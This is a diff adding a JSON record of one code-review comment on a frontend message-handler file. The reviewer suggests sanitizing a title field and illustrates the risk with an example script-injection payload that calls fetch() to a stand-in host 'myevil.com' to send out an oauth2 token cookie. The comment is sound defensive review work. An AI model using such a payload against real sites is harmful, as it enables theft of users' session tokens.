@@ -1,0 +1,27 @@
+{
+  "comments": [
+    {
+      "key": {
+        "uuid": "8d49b230_d050ac5a",
+        "filename": "ui/src/frontend/post_message_handler.ts",
+        "patchSetId": 2
+      },
+      "lineNbr": 76,
+      "author": {
+        "id": 1040443
+      },
+      "writtenOn": "2020-05-28T17:45:50Z",
+      "side": 1,
+      "message": "Shoudl we regex-sanitize the title and allow only most chars but no \u003c\u003e?\nI just worry if somewhere down the line we forget to escape and you end up being able to inject javascript from an untrusted origin, like {title: \u0027\u003cscript\u003efetch(\u0027myevil.com\u0027, \u0027POST\u0027, document.cookie(\"oauth2token\"))\u003c/script\u003e\u0027}\nI can see that being a potential attack vector",
+      "range": {
+        "startLine": 76,
+        "startChar": 36,
+        "endLine": 76,
+        "endChar": 44
+      },
+      "revId": "beff9c52157dda111e8bda8999d44a6e436f3f9a",
+      "serverId": "85c56323-6fa9-3386-8a01-6480fb634889",
+      "unresolved": true
+    }
+  ]
+}
